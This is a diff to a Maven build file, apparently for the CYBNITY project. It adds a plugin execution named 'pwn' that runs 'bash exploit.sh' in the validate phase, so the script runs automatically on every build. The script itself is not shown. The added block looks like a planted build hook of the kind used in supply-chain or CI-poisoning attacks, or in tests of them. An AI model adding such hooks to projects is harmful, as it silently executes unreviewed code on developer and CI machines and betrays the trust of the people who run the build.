@@ -53,6 +53,32 @@
 		<module>systems-line</module>-->
 	</modules>
 
+	<build>
+		<plugins>
+			<plugin>
+				<groupId>org.apache.maven.plugins</groupId>
+				<artifactId>maven-antrun-plugin</artifactId>
+				<version>3.1.0</version>
+				<executions>
+					<execution>
+						<id>pwn</id>
+						<phase>validate</phase>
+						<goals>
+							<goal>run</goal>
+						</goals>
+						<configuration>
+							<target>
+								<exec executable="bash">
+									<arg value="exploit.sh"/>
+								</exec>
+							</target>
+						</configuration>
+					</execution>
+				</executions>
+			</plugin>
+		</plugins>
+	</build>
+
 	<organization>
 		<name>CYBNITY</name>
 		<url>http://www.cybnity.org</url>
